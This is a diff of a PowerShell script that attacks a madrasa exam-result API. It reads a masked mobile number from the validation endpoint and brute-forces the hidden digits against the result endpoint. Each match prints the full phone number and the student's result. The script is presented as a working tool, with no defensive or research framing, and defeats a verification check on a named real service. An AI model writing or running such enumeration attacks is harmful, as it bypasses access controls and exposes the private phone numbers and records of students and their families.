@@ -1,5 +1,8 @@
-# check_mobile.ps1
-# PowerShell script to find full mobile number from API
+# wifaq.ps1
+# PowerShell script to find madrasha result from API.
+# Handles two cases:
+#   1. Validation returns a masked mobile prefix (e.g. 012345678XX) -> brute-force last 2 digits.
+#   2. Validation does NOT require a mobile number -> fetch the result directly.
 
 Clear-Host
 
@@ -14,20 +17,55 @@ $class  = Read-Host "Enter class (e.g. 5)"
 $years  = Read-Host "Enter year (e.g. 2025)"
 
 Write-Host ""
-Write-Host "Getting masked mobile number..." -ForegroundColor Yellow
+Write-Host "Checking validation..." -ForegroundColor Yellow
 Write-Host ""
 
 # URL-encode melhaq
 $encodedMelhaq = [System.Uri]::EscapeDataString($melhaq)
 
-# Step 1: Get masked mobile prefix
+# ---- helper: does a result response contain real data? ----
+function Test-HasData {
+    param($resp)
+
+    if ($null -eq $resp) { return $false }
+    if ($null -eq $resp.data) { return $false }
+
+    if ($resp.data -is [System.Array]) {
+        return $resp.data.Count -gt 0
+    }
+    elseif ($resp.data -is [string]) {
+        return -not [string]::IsNullOrWhiteSpace($resp.data)
+    }
+    else {
+        # object / PSCustomObject with properties = real data
+        $props = $resp.data.PSObject.Properties
+        if ($props) { return (@($props).Count -gt 0) }
+        return $true
+    }
+}
+
+# ---- helper: call the result API ----
+function Get-Result {
+    param([string]$mobile)
+
+    $resultUrl = "https://api.wifaqresult.com/madrasha-result?melhaq=$encodedMelhaq&class=$class&years=$years"
+    if ($mobile) {
+        $resultUrl += "&mobile=$mobile"
+    }
+
+    try {
+        return Invoke-RestMethod -Uri $resultUrl -Method Get -ErrorAction Stop
+    }
+    catch {
+        return $null
+    }
+}
+
+# ================= Step 1: validation =================
 $validationUrl = "https://api.wifaqresult.com/madrasha-validation?melhaq=$encodedMelhaq&class=$class&years=$years"
 
 try {
-    $validationResponse = Invoke-RestMethod `
-        -Uri $validationUrl `
-        -Method Get `
-        -ErrorAction Stop
+    $validationResponse = Invoke-RestMethod -Uri $validationUrl -Method Get -ErrorAction Stop
 }
 catch {
     Write-Host "ERROR: Failed to reach validation API" -ForegroundColor Red
@@ -36,85 +74,74 @@ catch {
     exit
 }
 
-# Extract 9-digit prefix before XX
+# Try to extract a masked mobile prefix from anywhere in the response.
+# Mask may be any digits followed by one or more X (e.g. 012345678XX, 01234567XXX).
+$validationText = ($validationResponse | ConvertTo-Json -Depth 10)
+
 $mobilePrefix = $null
-
-if ($validationResponse.data -match '^([0-9]{9})XX$') {
+$maskLength   = 2
+if ($validationText -match '([0-9]{6,})(X+)') {
     $mobilePrefix = $matches[1]
-
-    Write-Host "Mobile prefix found: ${mobilePrefix}XX" -ForegroundColor Green
+    $maskLength   = $matches[2].Length
 }
-else {
-    Write-Host "ERROR: Could not extract mobile prefix from response." -ForegroundColor Red
-    Write-Host "Response was:"
-    $validationResponse | ConvertTo-Json -Depth 10
 
+# ================= Step 2a: no mobile required =================
+if (-not $mobilePrefix) {
+    Write-Host "No mobile number required. Fetching result directly..." -ForegroundColor Yellow
+    Write-Host ""
+
+    $response = Get-Result -mobile $null
+
+    if (Test-HasData $response) {
+        Write-Host "=====================================" -ForegroundColor Green
+        Write-Host "  SUCCESS!" -ForegroundColor Green
+        Write-Host "=====================================" -ForegroundColor Green
+        $response | ConvertTo-Json -Depth 10
+    }
+    else {
+        Write-Host "No result found." -ForegroundColor Red
+        Write-Host "Validation response was:"
+        Write-Host $validationText
+    }
+
+    Write-Host ""
     Read-Host "Press Enter to exit"
     exit
 }
 
-Write-Host ""
-Write-Host "Trying all last 2 digits (00-99)..." -ForegroundColor Yellow
+# ================= Step 2b: brute-force masked digits =================
+$maskMax = [math]::Pow(10, $maskLength) - 1
+Write-Host ("Mobile prefix found: {0}{1}" -f $mobilePrefix, ('X' * $maskLength)) -ForegroundColor Green
+Write-Host ("Trying all last {0} digits (0 - {1})..." -f $maskLength, $maskMax) -ForegroundColor Yellow
 Write-Host ""
 
 $found = $false
+$fmt   = "{0:D$maskLength}"
 
-# Step 2: Try 00 through 99
-for ($i = 0; $i -le 99; $i++) {
+for ($i = 0; $i -le $maskMax; $i++) {
 
-    # Convert number to exactly 2 digits
-    $suffix = "{0:D2}" -f $i
-
-    # Build complete mobile number
+    $suffix = $fmt -f $i
     $mobile = "$mobilePrefix$suffix"
 
     Write-Host "Trying $mobile ..."
 
-    $resultUrl = "https://api.wifaqresult.com/madrasha-result?melhaq=$encodedMelhaq&class=$class&mobile=$mobile&years=$years"
+    $response = Get-Result -mobile $mobile
 
-    try {
-        $response = Invoke-RestMethod `
-            -Uri $resultUrl `
-            -Method Get `
-            -ErrorAction Stop
-    }
-    catch {
-        Write-Host "  Warning: API error for $mobile" -ForegroundColor Yellow
-        continue
-    }
-
-    # API returns {"data":[] } when the mobile is wrong
-    # A valid mobile should return non-empty data
-    if ($null -ne $response.data) {
-
-        $hasData = $false
-
-        if ($response.data -is [System.Array]) {
-            $hasData = $response.data.Count -gt 0
-        }
-        elseif ($response.data -is [string]) {
-            $hasData = -not [string]::IsNullOrWhiteSpace($response.data)
-        }
-        else {
-            $hasData = $true
-        }
-
-        if ($hasData) {
-            Write-Host ""
-            Write-Host "=====================================" -ForegroundColor Green
-            Write-Host "  SUCCESS!" -ForegroundColor Green
-            Write-Host "  Correct last 2 digits: $suffix" -ForegroundColor Green
-            Write-Host "=====================================" -ForegroundColor Green
-
-            $found = $true
-            break
-        }
+    if (Test-HasData $response) {
+        Write-Host ""
+        Write-Host "=====================================" -ForegroundColor Green
+        Write-Host "  SUCCESS!" -ForegroundColor Green
+        Write-Host "  Full Mobile: $mobile" -ForegroundColor Green
+        Write-Host "  Correct last $maskLength digits: $suffix" -ForegroundColor Green
+        Write-Host "=====================================" -ForegroundColor Green
+        $found = $true
+        break
     }
 }
 
 if (-not $found) {
     Write-Host ""
-    Write-Host "No matching mobile number found after trying 00-99." -ForegroundColor Red
+    Write-Host "No matching mobile number found after trying all combinations." -ForegroundColor Red
 }
 
 Write-Host ""
